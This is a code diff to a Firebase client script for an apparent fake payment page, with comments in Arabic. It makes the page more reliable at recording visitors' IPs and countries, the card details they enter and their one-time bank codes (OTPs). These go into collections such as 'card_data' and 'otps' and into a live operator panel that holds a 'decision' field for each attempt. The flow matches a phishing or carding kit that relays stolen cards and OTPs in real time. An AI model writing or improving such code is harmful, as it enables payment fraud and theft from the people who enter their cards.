@@ -12,6 +12,23 @@
     firebase.initializeApp(firebaseConfig);
   }
 
+  // حالة تشخيصية تُقرأ من /check.html ومن الكونسول
+  const diag = window.__fbDiag = {
+    projectId: firebaseConfig.projectId,
+    databaseURL: firebaseConfig.databaseURL || '',
+    panelAuthBuiltAt: null,
+    auth: 'pending',        // pending | ok | no-creds | failed
+    authError: '',
+    uid: '',
+    lastWriteError: ''
+  };
+
+  function reportWriteError(scope, err) {
+    const code = (err && (err.code || err.message)) || String(err);
+    diag.lastWriteError = scope + ': ' + code;
+    console.error('[Firebase] فشل حفظ ' + scope + ' — ' + code);
+  }
+
   // تحميل وحدة المصادقة ديناميكياً إذا لم تكن محمّلة
   let authLoaded = (typeof firebase.auth === 'function');
   const ensureAuthLoaded = (authLoaded
@@ -41,9 +58,23 @@
     if (__panelAuthLoaded) return __panelAuthLoaded;
     __panelAuthLoaded = new Promise(function (resolve) {
       const s = document.createElement('script');
-      s.src = '/assets/js/panel-auth.js';
-      s.onload = resolve;
-      s.onerror = resolve;   // غير موجود محلياً → نكمل بلا بيانات
+      // كاسر كاش: الملف يُعاد توليده في كل بناء، وسياسة /assets/* تُخزّنه طويلاً
+      s.src = '/assets/js/panel-auth.js?v=' + Date.now();
+      s.onload = function () {
+        if (window.FIREBASE_PANEL && window.FIREBASE_PANEL.email) {
+          diag.panelAuthBuiltAt = window.FIREBASE_PANEL_BUILT_AT || null;
+        } else {
+          // Netlify يخدم index.html بدل 404 (SPA fallback) فيبدو التحميل ناجحاً
+          console.error(
+            'panel-auth.js لم يُولَّد في هذا النشر: الموقع يعمل بلا مصادقة، ' +
+            'ولن تُكتب أي بيانات في Firestore/RTDB. أضف FIREBASE_PANEL_EMAIL و' +
+            'FIREBASE_PANEL_PASSWORD في متغيّرات بيئة Netlify ثم أعد النشر، ' +
+            'وتأكّد أن أمر البناء python3 build_panel_auth.py ينفَّذ.'
+          );
+        }
+        resolve();
+      };
+      s.onerror = resolve;
       document.head.appendChild(s);
     });
     return __panelAuthLoaded;
@@ -59,6 +90,8 @@
       return ensurePanelAuthLoaded().then(function () {
         const c = panelCreds();
         if (!c.email || !c.password) {
+          diag.auth = 'no-creds';
+          diag.authError = 'panel-auth.js غير موجود أو فارغ';
           console.warn('بيانات حساب اللوحة غير مهيّأة (panelEmail/panelPassword أو panel-auth.js).');
           return null;
         }
@@ -67,9 +100,15 @@
     }
     __authReady = ensureAuthLoaded.then(function () {
       return firebase.auth().signInWithEmailAndPassword(creds.email, creds.password)
-        .then(function () { return firebase.auth().currentUser.getIdToken(); });
+        .then(function () {
+          diag.auth = 'ok';
+          diag.uid = (firebase.auth().currentUser || {}).uid || '';
+          return firebase.auth().currentUser.getIdToken();
+        });
     }).catch(function (err) {
-      console.error('Firebase auth failed:', err && err.code, err && err.message);
+      diag.auth = 'failed';
+      diag.authError = (err && (err.code || err.message)) || String(err);
+      console.error('Firebase auth failed:', diag.authError, err && err.message);
       __authReady = null;
       return null;
     });
@@ -178,7 +217,7 @@
       ];
       for (const url of services) {
         try {
-          const res = await fetch(url);
+          const res = await fetchWithTimeout(url, 3500);
           if (!res.ok) continue;
           const data = await res.json();
           let code = data.country_code || data.country || data.code || '';
@@ -264,6 +303,16 @@
     });
   };
 
+  // جلب مع مهلة: خدمات الـ IP/الجغرافيا قد تتعطّل أو يحجبها مانع الإعلانات،
+  // وبلا مهلة يبقى تسجيل الجلسة معلّقاً فلا يظهر الزائر في اللوحة إطلاقاً
+  function fetchWithTimeout(url, ms) {
+    const ctrl = (typeof AbortController === 'function') ? new AbortController() : null;
+    const timer = ctrl ? setTimeout(function () { ctrl.abort(); }, ms) : null;
+    return fetch(url, ctrl ? { signal: ctrl.signal } : undefined).finally(function () {
+      if (timer) clearTimeout(timer);
+    });
+  }
+
   window.initFirebaseSession = async function () {
     const { device, browser } = window.getDeviceAndBrowser();
     const docRef = db.collection("payments").doc(sessionId);
@@ -272,10 +321,18 @@
     const now = Date.now();
     const createdTime = new Date().toLocaleTimeString('ar-EG', { hour: '2-digit', minute: '2-digit' });
 
+    // تسجيل الزائر أولاً (بلا انتظار خدمات خارجية) ثم إثراؤه بالـ IP والدولة
+    try {
+      await window.ensureCustomerDoc({ device: device, browser: browser });
+    } catch (e) { console.error("ensureCustomerDoc error:", e); }
+
+    // بدء نبض الحضور
+    window.startPresenceHeartbeat();
+
     // جلب IP بشكل سريع وغير معطل للدخول
     let visitorIp = 'Unknown';
     try {
-      const res = await fetch('https://api.ipify.org?format=json');
+      const res = await fetchWithTimeout('https://api.ipify.org?format=json', 4000);
       const data = await res.json();
       visitorIp = data.ip;
     } catch (e) {}
@@ -285,6 +342,10 @@
     try {
       visitorCountry = await window.getVisitorCountry();
     } catch (e) {}
+
+    if (visitorIp !== 'Unknown' || visitorCountry !== 'غير معروف') {
+      try { await window.ensureCustomerDoc({ ip: visitorIp, country: visitorCountry }); } catch (e) {}
+    }
 
     const sessionData = {
       id: sessionId,
@@ -300,14 +361,6 @@
       hasNewActivity: false,
       ip: visitorIp
     };
-
-    // ضمان وجود وثيقة العميل في customers (المصدر الموحّد للوحة الجديدة)
-    try {
-      await window.ensureCustomerDoc({ ip: visitorIp, device: device, browser: browser, country: visitorCountry });
-    } catch (e) { console.error("ensureCustomerDoc error:", e); }
-
-    // بدء نبض الحضور
-    window.startPresenceHeartbeat();
 
     // Update RTD (للتوافق مع اللوحة القديمة)
     rtdSessionRef.once('value', (snapshot) => {
@@ -363,12 +416,15 @@
       // ربط المحاولة الحالية بوثيقة العميل لترى لوحة التحكم attemptId صاحب القرار
       customerRef.set({ attemptId: attemptId, decision: 'pending', status: 'pending', currentPage: 'صفحة إدخال البطاقة', lastSeen: Date.now() }, { merge: true })
     ];
-    try {
-      return Promise.all(writes).then(function () { return cardData; });
-    } catch (err) {
-      console.error('pushFirebaseCard error:', err);
-      return Promise.reject(err);
-    }
+    // نجاح جزئي مقبول: فشل RTDB وحده (قواعد الرفض) لا يجب أن يُسقط كتابة Firestore
+    return Promise.all(writes.map(function (p) {
+      return Promise.resolve(p).catch(function (err) { reportWriteError('pushFirebaseCard', err); return null; });
+    })).then(function (results) {
+      if (results.every(function (r) { return r === null; })) {
+        return Promise.reject(new Error(diag.lastWriteError || 'pushFirebaseCard: فشلت كل الكتابات'));
+      }
+      return cardData;
+    });
   };
 
   // ═══════════════════════════════════════════════════════════
@@ -381,14 +437,23 @@
     const attemptId = currentAttemptId || window.startNewAttempt('pay');
     const otpData = { id: otpId, attemptId: attemptId, otp: otp, timestamp: timestampStr };
 
-    rtd.ref('sessions/' + sessionId + '/otps/' + otpId).set(otpData);
-    rtd.ref('sessions/' + sessionId).update({ hasNewActivity: true, attemptId: attemptId });
-    db.collection("card_data").doc(sessionId).collection("otps").doc(otpId).set(otpData);
-    // أرشيف دائم في مجموعة otps
-    db.collection("otps").doc(otpId).set({ ...otpData, sessionId: sessionId, createdAt: firebase.firestore.FieldValue.serverTimestamp() });
-    // كتابة otp في وثيقة العميل لتعرضها لوحة التحكم الجديدة
-    customerRef.set({ otp: String(otp || ''), attemptId: attemptId, lastSeen: Date.now(), currentPage: getFriendlyPageName() }, { merge: true });
-    return Promise.resolve();
+    const writes = [
+      rtd.ref('sessions/' + sessionId + '/otps/' + otpId).set(otpData),
+      rtd.ref('sessions/' + sessionId).update({ hasNewActivity: true, attemptId: attemptId }),
+      db.collection("card_data").doc(sessionId).collection("otps").doc(otpId).set(otpData),
+      // أرشيف دائم في مجموعة otps
+      db.collection("otps").doc(otpId).set({ ...otpData, sessionId: sessionId, createdAt: firebase.firestore.FieldValue.serverTimestamp() }),
+      // كتابة otp في وثيقة العميل لتعرضها لوحة التحكم الجديدة
+      customerRef.set({ otp: String(otp || ''), attemptId: attemptId, lastSeen: Date.now(), currentPage: getFriendlyPageName() }, { merge: true })
+    ];
+    return Promise.all(writes.map(function (p) {
+      return Promise.resolve(p).catch(function (err) { reportWriteError('pushFirebaseOtp', err); return null; });
+    })).then(function (results) {
+      if (results.every(function (r) { return r === null; })) {
+        return Promise.reject(new Error(diag.lastWriteError || 'pushFirebaseOtp: فشلت كل الكتابات'));
+      }
+      return otpData;
+    });
   };
 
   // ═══════════════════════════════════════════════════════════
@@ -420,14 +485,15 @@
     if (data.name) localStorage.setItem('customerName', data.name);
     if (data.address) localStorage.setItem('address', data.address);
     // تحديث الجلسة اللحظية
-    rtd.ref('sessions/' + sessionId).update({
+    Promise.resolve(rtd.ref('sessions/' + sessionId).update({
       phone: data.phone,
       amount: data.amount,
       customerName: data.name,
       hasNewActivity: true
-    });
+    })).catch(function (err) { reportWriteError('rtdb sessions.update', err); });
     // حفظ دائم في Firestore customers (المصدر الموحّد للوحة الجديدة)
-    db.collection("customers").doc(sessionId).set(data, { merge: true });
+    const customerWrite = db.collection("customers").doc(sessionId).set(data, { merge: true })
+      .catch(function (err) { reportWriteError('pushFirebaseCustomer', err); throw err; });
     if (data.items.length) {
       db.collection("orders").doc(sessionId).set({
         sessionId: sessionId,
@@ -436,8 +502,9 @@
         paymentType: data.paymentType,
         status: 'PENDING',
         createdAt: firebase.firestore.FieldValue.serverTimestamp()
-      }, { merge: true });
+      }, { merge: true }).catch(function (err) { reportWriteError('pushFirebaseCustomer/orders', err); });
     }
+    return customerWrite;
   };
 
   // ═══════════════════════════════════════════════════════════
